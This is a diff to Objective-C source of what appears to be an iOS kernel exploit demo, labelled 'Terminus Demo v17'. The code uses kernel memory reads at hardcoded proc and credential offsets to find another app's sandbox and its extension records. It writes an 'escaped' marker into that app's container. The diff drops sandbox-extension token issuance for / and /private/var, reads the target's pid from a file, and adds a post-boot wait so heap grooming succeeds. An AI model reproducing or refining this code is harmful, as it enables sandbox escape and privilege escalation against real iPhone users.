@@ -10,6 +10,8 @@
 #include <string.h>
 #include <sys/stat.h>
 #include <sys/sysctl.h>
+#include <sys/time.h>
+#include <time.h>
 #include <unistd.h>
 
 #import "bulk_session_lease.h"
@@ -39,6 +41,7 @@ static void DemoLog(NSString *line)
         dataUsingEncoding:NSUTF8StringEncoding];
     @try {
         [handle writeData:data];
+        [handle synchronizeFile];
     } @catch (__unused NSException *exception) {
     }
 }
@@ -621,52 +624,22 @@ static NSString *RCSbxRun(KRWInfo info, BOOL dryRun)
         return out;
     }
 
-    NSArray<NSString *> *targets = @[@"/", @"/private/var"];
-    NSMutableArray<NSArray<NSString *> *> *tokens = [NSMutableArray array];
-    for (NSString *path in targets) {
-        errno = 0;
-        char *token = sandbox_extension_issue_file(kRCSbxClass,
-            path.fileSystemRepresentation, 0);
-        int terr = errno;
-        [out appendFormat:@"issue %@ errno=%d ok=%d\n", path, terr,
-            token != NULL];
-        if (token) {
-            [tokens addObject:@[path, [NSString stringWithUTF8String:token]]];
-            free(token);
-        }
-    }
-    RCProgress(@"sbx issued=%lu", (unsigned long)tokens.count);
-
-    NSMutableString *tokenText = [NSMutableString string];
-    for (NSArray<NSString *> *pair in tokens) {
-        errno = 0;
-        int64_t th = sandbox_extension_consume(pair[1].UTF8String);
-        [out appendFormat:@"token %@ handle=%lld errno=%d\n", pair[0],
-            (long long)th, errno];
-        [tokenText appendFormat:@"%@\t%@\n", pair[0], pair[1]];
-    }
-    RCProgress(@"sbx consumed=%lu", (unsigned long)tokens.count);
-
-    NSString *tokenPath = [NSHomeDirectory()
-        stringByAppendingPathComponent:@"Documents/rc-tokens.txt"];
-    BOOL saved = RCWriteFile(tokenPath, tokenText);
-    [out appendFormat:@"saved tokens %@ ok=%d bytes=%lu\n", tokenPath, saved,
-        (unsigned long)tokenText.length];
-    RCProgress(@"sbx saved=%d", saved);
+    // v17: the official flow probes right after ClearLength and only issues
+    // / and /private/var tokens as a belt-and-braces step; v15/v16 died right
+    // at sandbox_extension_consume.  Skip issue/consume entirely and probe.
+    RCSbxProbe(out, @"wide");
+    RCProgress(@"sbx probe done");
+    RCSbxProbeAfter(out);
 
     NSString *dshDir = RCFindContainer(@"com.wsw.dsh-ios");
     [out appendFormat:@"dsh_container=%@\n", dshDir ?: @"not found"];
     if (dshDir.length) {
         NSString *dst = [[dshDir stringByAppendingPathComponent:@"tmp"]
-            stringByAppendingPathComponent:@"rc-tokens.txt"];
-        BOOL wrote = RCWriteFile(dst, tokenText);
-        [out appendFormat:@"dsh_tokens %@ ok=%d\n", dst, wrote];
-        RCProgress(@"sbx dsh_tokens=%d", wrote);
+            stringByAppendingPathComponent:@"rc-escape.txt"];
+        BOOL wrote = RCWriteFile(dst, @"v17 escaped\n");
+        [out appendFormat:@"dsh_write %@ ok=%d\n", dst, wrote];
+        RCProgress(@"sbx dsh_write=%d", wrote);
     }
-
-    RCSbxProbe(out, @"wide");
-    RCProgress(@"sbx probe done");
-    RCSbxProbeAfter(out);
     RCProgress(@"sbx done");
     return out;
 }
@@ -828,50 +801,59 @@ static NSString *RCDshRun(KRWInfo info)
 
     NSString *dshDir = RCFindContainer(@"com.wsw.dsh-ios");
     [out appendFormat:@"[DSH] container=%@\n", dshDir ?: @"not found"];
-
-    RCDuoProcCandidate cands[8] = {0};
-    unsigned ncand = RCDuoProcScanByName("dsh", info.kernelSlide, cands, 8);
-    [out appendFormat:@"[DSH] scan candidates=%u readfail=%u err=%@\n",
-        ncand, gRCSbxReadFailures, gRCSbxLastReadError ?: @"-"];
-    if (ncand > 8) ncand = 8;
-
-    BOOL found = NO;
-    pid_t dpid = 0;
-    uint64_t proc = 0, cred = 0;
-    RCSbxLocation loc;
-    memset(&loc, 0, sizeof loc);
-    for (unsigned i = 0; i < ncand && !found; i++) {
-        uint64_t p = cands[i].proc;
-        uint64_t ro = RCSbxPointer(p + 0x18);
-        uint64_t c = ro ? RCSbxPointer(ro + 0x30) : 0;
-        uint64_t uidq = 0;
-        if (c) RCSbxRead(c + 0x18, &uidq, sizeof uidq);
-        [out appendFormat:
-            @"[DSH] cand pid=%d proc=0x%llx comm=%s ro=0x%llx cred=0x%llx uid=%u\n",
-            cands[i].pid, p, cands[i].name, ro, c,
-            (uint32_t)(uidq & 0xffffffffULL)];
-        if (!dshDir.length || !c) continue;
-        if (RCLocateSandbox(c, dshDir.fileSystemRepresentation, NO, &loc,
-                            out, @"DSH")) {
-            found = YES;
-            dpid = cands[i].pid;
-            proc = p;
-            cred = c;
-        }
+    if (!dshDir.length) {
+        [out appendString:@"FAIL: DSH container not visible (sandbox not wide)\n"];
+        RCProgress(@"dsh fail container");
+        return out;
     }
-    if (!found) {
-        [out appendString:@"FAIL: DSH process not found\n"];
+
+    // v17: never walk allproc (thousands of reads).  DSH drops its pid in
+    // <container>/tmp/dsh_pid.txt.
+    NSString *pidPath = [[dshDir stringByAppendingPathComponent:@"tmp"]
+        stringByAppendingPathComponent:@"dsh_pid.txt"];
+    NSString *pidText = [NSString stringWithContentsOfFile:pidPath
+        encoding:NSUTF8StringEncoding error:NULL];
+    pid_t dpid = (pid_t)atoi(pidText.UTF8String);
+    [out appendFormat:@"[DSH] pidfile=%@ pid=%d\n", pidPath, dpid];
+    RCProgress(@"dsh pid=%d", dpid);
+    if (dpid <= 0) {
+        [out appendString:@"FAIL: no dsh pid file\n"];
         RCProgress(@"dsh fail pid");
         return out;
     }
 
+    uint64_t proc = RCDuoProcForPID(dpid, info.kernelSlide);
+    uint64_t ro = proc ? RCSbxPointer(proc + 0x18) : 0;
+    uint64_t cred = ro ? RCSbxPointer(ro + 0x30) : 0;
     [out appendFormat:
-        @"[DSH] pid=%d proc=0x%llx cred=0x%llx labelOff=0x%x label=0x%llx sandbox=0x%llx set=0x%llx first_ext=0x%llx path=%s\n",
-        dpid, proc, cred, loc.labelOffset, loc.label, loc.sandbox, loc.set,
+        @"[DSH] pid=%d proc=0x%llx ro=0x%llx cred=0x%llx readfail=%u err=%@\n",
+        dpid, proc, ro, cred, gRCSbxReadFailures,
+        gRCSbxLastReadError ?: @"-"];
+    RCProgress(@"dsh proc=0x%llx ro=0x%llx cred=0x%llx", proc, ro, cred);
+    if (!cred) {
+        [out appendString:@"FAIL: DSH ucred unreadable\n"];
+        RCProgress(@"dsh fail cred");
+        return out;
+    }
+
+    RCSbxLocation loc;
+    memset(&loc, 0, sizeof loc);
+    if (!RCLocateSandbox(cred, dshDir.fileSystemRepresentation, NO, &loc,
+                         out, @"DSH")) {
+        [out appendString:@"FAIL: DSH sandbox not found\n"];
+        RCProgress(@"dsh fail locate");
+        return out;
+    }
+    [out appendFormat:
+        @"[DSH] labelOff=0x%x label=0x%llx sandbox=0x%llx set=0x%llx first_ext=0x%llx path=%s\n",
+        loc.labelOffset, loc.label, loc.sandbox, loc.set,
         loc.first.extension, loc.first.path];
+    RCProgress(@"dsh located set=0x%llx", loc.set);
+
     RCExtRecord records[8] = {0};
     int matches = RCCollectExtensions(loc.set,
         dshDir.fileSystemRepresentation, NO, records, 8, out, @"DSH", NO);
+    [out appendFormat:@"[DSH] matches=%d\n", matches];
     for (int i = 0; i < matches && i < 8; i++) {
         uint64_t len = 0;
         RCSbxRead(records[i].lengthAddress, &len, sizeof len);
@@ -894,10 +876,10 @@ static NSString *RCDemoRunKernelCommands(NSString *text, KRWInfo info)
     int mte = 0;
     size_t mteSize = sizeof mte;
     sysctlbyname("hw.optional.arm.FEAT_MTE", &mte, &mteSize, NULL, 0);
-    [out appendFormat:@"# Terminus Demo kernel commands\n"
+    [out appendFormat:@"# Terminus Demo v17 kernel commands\n"
         @"# base=0x%llx slide=0x%llx caps=0x%llx mte=%d\n",
         info.kernelBase, info.kernelSlide, info.capabilities, mte];
-    RCProgress(@"cmd begin mte=%d", mte);
+    RCProgress(@"cmd begin build=v17 mte=%d", mte);
     gRCSbxReadFailures = 0;
     gRCSbxLastReadError = nil;
     NSString *admitError = nil;
@@ -1057,6 +1039,35 @@ static NSString *RCDemoCommandText(NSString **sourceOut)
     return text;
 }
 
+// v17: the official bridge refuses to run inside the first 90 s after boot
+// (daemons page in, ANE loads and stack groom are unreliable).  Wait for 120 s.
+static void RCWaitBootSettled(void)
+{
+    for (int i = 0; i < 900; i++) {
+        struct timeval boot = {0};
+        size_t size = sizeof boot;
+        if (sysctlbyname("kern.boottime", &boot, &size, NULL, 0) != 0 ||
+            boot.tv_sec <= 0) {
+            DemoLog(@"boot wait: kern.boottime unavailable");
+            return;
+        }
+        double age = (double)time(NULL) -
+            ((double)boot.tv_sec + (double)boot.tv_usec / 1e6);
+        if (age >= 120.0) {
+            DemoLog([NSString stringWithFormat:
+                @"boot age=%.0f s >= 120 s, starting", age]);
+            RCProgress(@"boot age=%.0f ok", age);
+            return;
+        }
+        if (i % 10 == 0) {
+            DemoLog([NSString stringWithFormat:
+                @"boot wait age=%.0f s (need 120)", age]);
+            RCProgress(@"wait boot age=%.0f", age);
+        }
+        sleep(1);
+    }
+}
+
 static BOOL RunDuo(void (^report)(DemoPhase))
 {
     RCDuoWorkerIOPrepareLocalToken();
@@ -1118,6 +1129,7 @@ void RemoteCallRun(void (^phase)(DemoPhase))
 {
     void (^report)(DemoPhase) = [phase copy];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        RCWaitBootSettled();
         NSString *machine = nil;
         NSString *build = nil;
         RCDemoTarget target = RCDemoCurrentTarget(&machine, &build);
